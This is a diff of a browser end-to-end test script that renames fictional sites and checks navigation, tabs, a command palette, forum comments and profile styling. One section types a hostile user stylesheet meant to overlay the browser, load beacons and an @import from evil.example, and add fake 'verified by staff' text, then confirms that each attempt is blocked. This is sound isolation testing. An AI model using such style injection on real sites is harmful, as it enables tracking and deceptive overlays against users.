@@ -189,7 +189,7 @@ async function main(): Promise<void> {
   await page.goto(base);
   await waitDeep(page, `.item`);
   await shot(page, "01-browser-timeline");
-  await check("tab is titled by the page", (await page.$eval(".btab[aria-selected=true] .btab-title", (e) => e.textContent)).includes("murmur"));
+  await check("tab is titled by the page", (await page.$eval(".btab[aria-selected=true] .btab-title", (e) => e.textContent)).includes("Quipline"));
   await check("items are articles in a feed list, with times as <time datetime>", (await deepCount(page, "ol.items[role=feed] > li > article.item time[datetime]")) > 2);
 
   // Installable and offline-capable: the manifest is linked, the service worker controls the page and cached the shell.
@@ -211,7 +211,7 @@ async function main(): Promise<void> {
   await clickDeep(page, `.reaction[data-prop=like]`);
   await clickText(page, ".byline-time", "s");
   await waitDeep(page, `.focused`);
-  await check("the address bar shows the post's URL", (await activeUrl(page)).startsWith("https://murmur.social/post/"));
+  await check("the address bar shows the post's URL", (await activeUrl(page)).startsWith("https://quipline.social/post/"));
   await clickDeep(page, `.focused .replies .composer .cm-content`);
   await page.keyboard.type("replying from the thread view");
   await chord(page, "Enter");
@@ -219,7 +219,7 @@ async function main(): Promise<void> {
   await shot(page, "02-thread");
   await page.click(".nav-btn[title^='Back']");
   await waitDeep(page, `.space-lead .composer`);
-  await check("back returns to the timeline", (await activeUrl(page)) === "https://murmur.social/");
+  await check("back returns to the timeline", (await activeUrl(page)) === "https://quipline.social/");
 
   // Recomposing a platform: take the likes off this timeline and add sorting, for this viewer only.
   await page.click('[data-tool="parts"]');
@@ -290,7 +290,7 @@ async function main(): Promise<void> {
   // A link to another site opens it in a new tab.
   const before = await tabCount(page);
   await clickText(page, ".member", "tomek");
-  await check("a profile link from chat opens a new tab on the timeline site", (await tabCount(page)) === before + 1 && (await activeUrl(page)).startsWith("https://murmur.social/@"));
+  await check("a profile link from chat opens a new tab on the timeline site", (await tabCount(page)) === before + 1 && (await activeUrl(page)).startsWith("https://quipline.social/@"));
   await waitDeep(page, `.profile-name`);
   await shot(page, "05-profile-in-new-tab");
 
@@ -303,7 +303,7 @@ async function main(): Promise<void> {
   await page.keyboard.press("ArrowDown");
   await page.keyboard.press("Enter");
   await waitDeep(page, `.item`);
-  await check("the suggestion opens the forum", (await activeUrl(page)).startsWith("https://thicket.forum/"));
+  await check("the suggestion opens the forum", (await activeUrl(page)).startsWith("https://threadhouse.forum/"));
   await check("this community's own composition has no downvotes", (await deepCount(page, '.reaction[data-value="-1"]')) === 0 && (await deepCount(page, '.reaction[data-value="1"]')) > 0);
   const scoreOf = () => page.evaluate(() => deepAll(".reactions-score")[0]?.textContent ?? "");
   const scoreBefore = await scoreOf();
@@ -318,7 +318,7 @@ async function main(): Promise<void> {
   const reply = `${S}.focused .item[data-depth="0"] > .item-foot > .replies > .composer`;
   await page.waitForSelector(`${reply} .cm-content`);
   await page.click(`${reply} .cm-content`);
-  await page.keyboard.type("commenting from the **browser**, with `code` and a [link](https://loam.notes/)");
+  await page.keyboard.type("commenting from the **browser**, with `code` and a [link](https://jotter.notes/)");
   await page.keyboard.press("Enter");
   await page.keyboard.type("> and a quote");
   await check("bold is drawn while typing", (await page.$(`${reply} .cm-content strong`)) !== null);
@@ -331,7 +331,7 @@ async function main(): Promise<void> {
   await expectText(page, "commenting from the", "forum comment appears");
   await check(
     "the comment is drawn by the reader: bold, code, link and quote, no marks",
-    await page.evaluate(() => deepAll(".item .text").some((e) => e.querySelector("strong") !== null && e.querySelector("code") !== null && e.querySelector("a[href='https://loam.notes/']") !== null && e.querySelector("blockquote") !== null && !e.textContent.includes("**"))),
+    await page.evaluate(() => deepAll(".item .text").some((e) => e.querySelector("strong") !== null && e.querySelector("code") !== null && e.querySelector("a[href='https://jotter.notes/']") !== null && e.querySelector("blockquote") !== null && !e.textContent.includes("**"))),
   );
   await shot(page, "08-forum-post");
 
@@ -339,15 +339,15 @@ async function main(): Promise<void> {
   await chord(page, "k");
   await page.waitForSelector(".palette:popover-open");
   await shot(page, "17-palette-open");
-  await page.keyboard.type("loam");
+  await page.keyboard.type("jotter");
   const options = await page.$$eval(".palette-option", (els) => els.map((e) => e.textContent));
-  await check(`the palette filters to the query (${options.join(" | ")})`, options.length === 1 && (options[0] ?? "").includes("Open loam"));
+  await check(`the palette filters to the query (${options.join(" | ")})`, options.length === 1 && (options[0] ?? "").includes("Open Jotter"));
   await check("the field names the active option", (await page.$eval(".palette-input", (e) => e.getAttribute("aria-activedescendant"))) === "palette-app-notes");
   await shot(page, "18-palette-filtered");
   const tabsBeforePick = await tabCount(page);
   await page.keyboard.press("Enter");
   await page.waitForSelector(".space-frame >>> .tree");
-  await check("picking runs the command (a loam tab opens)", (await tabCount(page)) === tabsBeforePick + 1 && (await activeUrl(page)).startsWith("https://loam.notes/"));
+  await check("picking runs the command (a Jotter tab opens)", (await tabCount(page)) === tabsBeforePick + 1 && (await activeUrl(page)).startsWith("https://jotter.notes/"));
   await check("the palette closed", (await page.$(".palette:popover-open")) === null);
   await chord(page, "w");
 
@@ -456,7 +456,7 @@ async function main(): Promise<void> {
   await clickText(page, ".menu-row", "Vertical tabs");
 
   // DMs, by address.
-  await address(page, "porch.chat");
+  await address(page, "roomful.chat");
   await page.evaluate(() => { deepAll(".channel").find((c) => c.querySelector(".channel-name")?.textContent === "tomek")?.click(); });
   await expectText(page, "did you see dae's heron", "DM history loads");
   await shot(page, "10-dm");
@@ -480,7 +480,7 @@ async function main(): Promise<void> {
 
   // Photos and stories as Tomek.
   await asDevice(page, "tomek's laptop");
-  await address(page, "https://glimpse.photos/");
+  await address(page, "https://photoloop.pics/");
   await waitDeep(page, `.media-image`, { timeout: 6000 }).catch(() => problems.push("no photos as tomek"));
   await Bun.sleep(1000);
   const loaded = await page.evaluate(() => deepAll(".media-image").filter((i) => (i as HTMLImageElement).naturalWidth > 0).length);
@@ -494,7 +494,7 @@ async function main(): Promise<void> {
   } else problems.push("no stories bar for tomek");
 
   // An owner-styled space seen by someone else: Wren styled her own profile; Tomek sees it her way.
-  await address(page, "murmur.social");
+  await address(page, "quipline.social");
   await clickText(page, ".byline-name", "wren");
   await waitDeep(page, `.profile-name`);
   await Bun.sleep(600);
@@ -510,7 +510,7 @@ async function main(): Promise<void> {
 
   // An escape attempt: Dae writes a stylesheet meant to cover the browser, fetch a beacon and put words in the page.
   await asDevice(page, "dae's tablet");
-  await address(page, "murmur.social");
+  await address(page, "quipline.social");
   await clickText(page, ".byline-name", "dae");
   await waitDeep(page, `.profile-name`);
   const daeProfile = await activeUrl(page);
@@ -520,7 +520,7 @@ async function main(): Promise<void> {
   await page.waitForSelector(".style-source .cm-content");
   await typeSource(page, `:host { position: fixed !important; inset: 0 !important; z-index: 2147483647 !important; }
 .space { position: fixed; inset: -400px -400px 0 -400px; z-index: 2147483647; background: red; background-image: url(https://evil.example/beacon?css); }
-.profile-name::after { content: " verified by porch staff"; }
+.profile-name::after { content: " verified by Roomful staff"; }
 .profile-bio { background-image: \\75 rl(https://evil.example/escaped); }
 @import "https://evil.example/more.css";`);
   await Bun.sleep(2500);
@@ -540,13 +540,13 @@ async function main(): Promise<void> {
   await check("the tabs are still on top, not covered", await at(".btab"));
   await check("the bar naming who styled it is still on top", await at(".space-bar"));
   await check("no request left for the beacon", !requests.some((u) => u.includes("evil.example")));
-  await check("no words were added to the page", !(await page.evaluate(() => deepText().includes("verified by porch staff"))));
+  await check("no words were added to the page", !(await page.evaluate(() => deepText().includes("verified by Roomful staff"))));
   await shot(page, "28-escape-attempt-seen-by-tomek");
 
   // The style editor, as Wren on her own profile: pick, change, see the source; write source, see the controls.
   await asDevice(page, "priya's phone");
   await asPersona(page, "wren 🕯️");
-  await address(page, "murmur.social");
+  await address(page, "quipline.social");
   await clickText(page, ".byline-name", "wren");
   await page.waitForSelector('[data-tool="look"]');
   await page.click('[data-tool="look"]');
@@ -582,7 +582,7 @@ async function main(): Promise<void> {
   await asPersona(page, "priya ✿");
 
   // Notes, on Priya's phone.
-  await address(page, "loam");
+  await address(page, "jotter");
   await waitDeep(page, `.tree`);
   await clickText(page, ".tree-link", "projects");
   await Bun.sleep(400);
